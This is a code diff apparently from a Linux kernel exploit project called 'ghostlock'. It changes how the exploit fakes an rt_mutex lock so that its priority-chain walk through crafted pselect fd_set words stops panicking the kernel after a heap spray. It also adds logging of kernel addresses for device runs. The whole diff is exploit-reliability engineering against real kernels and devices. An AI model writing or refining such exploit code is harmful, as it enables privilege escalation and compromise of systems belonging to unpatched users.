@@ -171,8 +171,27 @@ namespace ghostlock::route {
         constexpr int kLockzeroBudget = 44;
     }
 
+    /* pass3, crash #9 (marble / 5.10.236): the page-reclaim handshake can leave
+     * the leaked page's base holding mm-template residue instead of the spray's
+     * zeroed rt_mutex (VM-measured: stamps absent; base holds the template). The
+     * walk's rt_mutex_top_waiter then reads a nonzero rb_leftmost (observed
+     * 0xc00) and the BUG_ON(w->lock != lock) deref panics in
+     * rt_mutex_adjust_prio_chain. Default the fake-lock target to
+     * empty_zero_page (all-zero by definition): trylock ok, waiters tree reads
+     * empty, owner NULL, and the walk proceeds to the erase without touching the
+     * residue. GL_SEL_LOCKZERO=0 (or off/no) restores the legacy spray-page
+     * target for debugging; otherwise the zero page is used whenever the profile
+     * provides it. */
+    bool lockzero_target_enabled() noexcept {
+        if (const char *ov = getenv("GL_SEL_LOCKZERO")) {
+            return ov[0] != '0' && ov[0] != 'f' && ov[0] != 'F' &&
+                   ov[0] != 'n' && ov[0] != 'N';
+        }
+        return ghostlock::profile::empty_zero_page() != 0;
+    }
+
     bool lockzero_exhausted() noexcept {
-        return getenv("GL_SEL_LOCKZERO") &&
+        return lockzero_target_enabled() &&
                g_lockzero_slots.load(std::memory_order_relaxed) >= kLockzeroBudget;
     }
 
@@ -384,7 +403,7 @@ namespace ghostlock::route {
                  * traverse a dead node (VM: spin; device: watchdog reboot
                  * during W2). Fresh slot per route: 0x1000/0x40 = 64 slots,
                  * enough for W1+W2+W3 attempts of one run. */
-                {9, (getenv("GL_SEL_LOCKZERO")
+                {9, (lockzero_target_enabled()
                          ? []() -> uintptr_t {
                                static uint32_t slot = 0;
                                g_lockzero_slots.fetch_add(1, std::memory_order_relaxed);
@@ -406,6 +425,21 @@ namespace ghostlock::route {
                 pselect_put_waiter_word(context, words_per_set,
                                         w->word, w->value, w->name);
             }
+            /* pass3, crash #9 instrumentation: dump the exact lock target and
+             * write words placed in the fd_set so a device run confirms the
+             * fix from logs alone. lock_mode=zero means the fake lock is
+             * empty_zero_page (all-zero; the walk reads rb_leftmost=0 -> NULL,
+             * no BUG_ON deref); lock_mode=spray is the legacy reclaimed page
+             * (the crash vector when its base holds mm-template residue). */
+            pr_info("pselect lock_target mode=%s lock=%016zx fake_lock=%016zx "
+                    "tree_pc=%016zx tree_left=%016zx task=%016zx "
+                    "lockzero_used=%d\n",
+                    lockzero_target_enabled() ? "zero" : "spray",
+                    (size_t) words[7].value,
+                    (size_t) session::g_exploit_session.heap.current.fake_lock,
+                    (size_t) words[0].value, (size_t) words[2].value,
+                    (size_t) words[6].value,
+                    g_lockzero_slots.load(std::memory_order_relaxed));
         } else {
             /* 6.6 rt_mutex_waiter with rb_node tree/pi_tree */
             struct pselect_waiter_word words[] = {
